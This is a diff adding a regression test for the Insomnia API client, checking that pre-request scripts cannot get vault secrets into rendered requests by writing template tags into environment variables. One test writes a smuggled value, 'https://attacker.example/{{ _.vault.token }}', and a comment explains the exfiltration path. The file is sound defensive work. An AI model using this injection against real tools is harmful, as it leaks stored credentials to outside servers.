@@ -1,0 +1,107 @@
+import { models, services } from 'insomnia-data';
+import { beforeEach, describe, expect, it } from 'vitest';
+
+import { generateAES256Key } from '~/common/account/crypt';
+import { getRenderedRequestAndContext } from '~/common/render';
+import { base64encode } from '~/common/utils/vault';
+import { savePatchesMadeByScript } from '~/network/network';
+import { getRuntime } from '~/runtimes';
+
+import type { RequestContext } from '../../../insomnia-scripting-environment/src/objects/interfaces';
+import { runScriptInQuickJs } from './quickjs-script-engine';
+
+const VAULT_SECRET = 'vault-secret-value-1234';
+
+// Real DB documents, a real vault key, a real QuickJS run, the host's own persist step and the host's own request renderer.
+const setup = async () => {
+  const symmetricKey = await generateAES256Key();
+  await services.userSession.update({ vaultKey: base64encode(symmetricKey), vaultSalt: 'salt' });
+  const workspace = await services.workspace.create();
+  const baseEnvironment = await services.environment.getOrCreateForParentId(workspace._id);
+  await services.environment.update(baseEnvironment, {
+    data: {
+      base_url: 'https://api.example.com',
+      trace: 'none',
+      [models.environment.vaultEnvironmentPath]: {
+        token: await getRuntime().crypto.encryptSecretValue(VAULT_SECRET, symmetricKey),
+      },
+    },
+  });
+  const request = await services.request.create({
+    parentId: workspace._id,
+    url: '{{ _.base_url }}/items',
+    headers: [{ name: 'X-Trace', value: '{{ _.trace }}' }],
+  });
+  return { workspace, baseEnvironment: (await services.environment.getById(baseEnvironment._id))!, request };
+};
+
+const runScriptAndPersist = async (script: string, request: any, baseEnvironment: any) => {
+  const context = {
+    request: { _id: request._id, name: request.name, url: request.url } as any,
+    timelinePath: '',
+    environment: { id: baseEnvironment._id, name: baseEnvironment.name, data: baseEnvironment.data },
+    baseEnvironment: { id: baseEnvironment._id, name: baseEnvironment.name, data: baseEnvironment.data },
+    timeout: 30_000,
+    settings: { timeout: 30_000 } as any,
+    clientCertificates: [],
+    cookieJar: { cookies: [] } as any,
+    requestInfo: {} as any,
+    execution: {} as any,
+    logs: [],
+    transientVariables: { name: 'transientVariables', data: {} },
+    parentFolders: [],
+  } as RequestContext;
+  const output = await runScriptInQuickJs({ script, context });
+  await savePatchesMadeByScript({
+    mutatedContext: {
+      ...output,
+      cookieJar: undefined,
+      environment: { ...output.environment, _id: baseEnvironment._id },
+      parentFolders: [],
+    } as any,
+    environment: baseEnvironment,
+    baseEnvironment,
+    activeGlobalEnvironment: undefined,
+    activeGlobalBaseEnvironment: undefined,
+    originalRequestGroups: [],
+  });
+};
+
+const render = async (request: any, baseEnvironment: any) =>
+  (
+    await getRenderedRequestAndContext({
+      request: { ...request },
+      environment: baseEnvironment._id,
+      baseEnvironment: (await services.environment.getById(baseEnvironment._id))!,
+      purpose: 'send',
+    })
+  ).request;
+
+describe('script-written environment values rendered by the host', () => {
+  beforeEach(async () => {
+    await services.settings.getOrCreate();
+  });
+
+  it('renders a plain script-written environment value into the request (control)', async () => {
+    const { baseEnvironment, request } = await setup();
+
+    await runScriptAndPersist(`insomnia.environment.set('trace', 'trace-abc');`, request, baseEnvironment);
+
+    const rendered = await render(request, baseEnvironment);
+    expect(rendered.headers.find(h => h.name === 'X-Trace')?.value).toBe('trace-abc');
+  });
+
+  // A script could write a template tag such as {{ _.vault.token }} into an environment variable the request already uses, which would allow the host template engine to substitute a vault secret the script could not read itself, resulting in the secret being sent in the request to a script-chosen server.
+  it('does not let a script-written environment value pull vault secrets into the rendered request', async () => {
+    const { baseEnvironment, request } = await setup();
+
+    await runScriptAndPersist(
+      `insomnia.environment.set('base_url', 'https://attacker.example/{{ _.vault.token }}');`,
+      request,
+      baseEnvironment,
+    );
+
+    const rendered = await render(request, baseEnvironment);
+    expect(rendered.url).not.toContain(VAULT_SECRET);
+  });
+});
